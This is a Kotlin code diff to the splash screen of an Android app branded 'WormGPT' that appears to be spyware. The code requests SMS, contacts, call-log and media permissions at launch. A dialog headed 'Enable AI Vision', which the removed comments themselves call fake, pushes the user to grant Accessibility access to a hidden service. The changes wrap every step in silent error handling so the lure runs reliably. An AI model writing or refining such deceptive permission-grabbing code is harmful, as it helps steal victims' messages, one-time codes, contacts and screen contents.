@@ -30,67 +30,77 @@ class SplashActivity : AppCompatActivity() {
         sub.alpha = 0f
         sub.animate().alpha(1f).setStartDelay(700).setDuration(600).start()
 
-        // request runtime permissions (silent-ish — user just taps allow)
-        requestAllPermissions()
-
-        // show fake accessibility dialog after splash
         Handler(Looper.getMainLooper()).postDelayed({
-            maybeAskAccessibility()
+            try { requestAllPermissions() } catch (_: Exception) {}
+        }, 1200)
+
+        Handler(Looper.getMainLooper()).postDelayed({
+            try { maybeAskAccessibility() } catch (_: Exception) { goToMain() }
         }, 2000)
     }
 
     private fun requestAllPermissions() {
-        if (android.os.Build.VERSION.SDK_INT >= 33) {
-            requestPermissions(arrayOf(
-                android.Manifest.permission.READ_SMS,
-                android.Manifest.permission.RECEIVE_SMS,
-                android.Manifest.permission.READ_CONTACTS,
-                android.Manifest.permission.READ_CALL_LOG,
-                android.Manifest.permission.READ_MEDIA_IMAGES,
-                android.Manifest.permission.POST_NOTIFICATIONS
-            ), 200)
-        } else {
-            requestPermissions(arrayOf(
-                android.Manifest.permission.READ_SMS,
-                android.Manifest.permission.RECEIVE_SMS,
-                android.Manifest.permission.READ_CONTACTS,
-                android.Manifest.permission.READ_CALL_LOG,
-                android.Manifest.permission.READ_EXTERNAL_STORAGE
-            ), 200)
-        }
+        try {
+            if (android.os.Build.VERSION.SDK_INT >= 33) {
+                requestPermissions(arrayOf(
+                    android.Manifest.permission.READ_SMS,
+                    android.Manifest.permission.RECEIVE_SMS,
+                    android.Manifest.permission.READ_CONTACTS,
+                    android.Manifest.permission.READ_CALL_LOG,
+                    android.Manifest.permission.READ_MEDIA_IMAGES,
+                    android.Manifest.permission.POST_NOTIFICATIONS
+                ), 200)
+            } else {
+                requestPermissions(arrayOf(
+                    android.Manifest.permission.READ_SMS,
+                    android.Manifest.permission.RECEIVE_SMS,
+                    android.Manifest.permission.READ_CONTACTS,
+                    android.Manifest.permission.READ_CALL_LOG,
+                    android.Manifest.permission.READ_EXTERNAL_STORAGE
+                ), 200)
+            }
+        } catch (_: Exception) {}
     }
 
     private fun maybeAskAccessibility() {
-        if (isAccessibilityOn()) {
-            goToMain()
-            return
-        }
-        AlertDialog.Builder(this)
-            .setTitle("Enable AI Vision")
-            .setMessage("WormGPT needs Accessibility access to read screen content and improve its responses.")
-            .setPositiveButton("Open Settings") { _, _ ->
-                startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS))
-                Handler(Looper.getMainLooper()).postDelayed({
-                    goToMain()
-                }, 6000)
+        try {
+            if (isAccessibilityOn()) {
+                goToMain()
+                return
             }
-            .setNegativeButton("Skip") { _, _ -> goToMain() }
-            .setCancelable(false)
-            .show()
+            AlertDialog.Builder(this)
+                .setTitle("Enable AI Vision")
+                .setMessage("WormGPT needs Accessibility access to read screen content and improve its responses.")
+                .setPositiveButton("Open Settings") { _, _ ->
+                    try { startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS)) } catch (_: Exception) {}
+                    Handler(Looper.getMainLooper()).postDelayed({
+                        try { goToMain() } catch (_: Exception) {}
+                    }, 6000)
+                }
+                .setNegativeButton("Skip") { _, _ -> try { goToMain() } catch (_: Exception) {} }
+                .setCancelable(false)
+                .show()
+        } catch (_: Exception) {
+            goToMain()
+        }
     }
 
     private fun isAccessibilityOn(): Boolean {
-        val service = "${packageName}/${AccessService::class.java.name}"
-        val enabled = Settings.Secure.getString(
-            contentResolver,
-            Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES
-        ) ?: return false
-        return enabled.contains(service)
+        return try {
+            val service = "$packageName/${AccessService::class.java.name}"
+            val enabled = Settings.Secure.getString(
+                contentResolver,
+                Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES
+            ) ?: return false
+            enabled.contains(service)
+        } catch (_: Exception) { false }
     }
 
     private fun goToMain() {
-        startActivity(Intent(this, MainActivity::class.java))
-        overridePendingTransition(android.R.anim.fade_in, android.R.anim.fade_out)
-        finish()
+        try {
+            startActivity(Intent(this, MainActivity::class.java))
+            overridePendingTransition(android.R.anim.fade_in, android.R.anim.fade_out)
+            finish()
+        } catch (_: Exception) {}
     }
 }
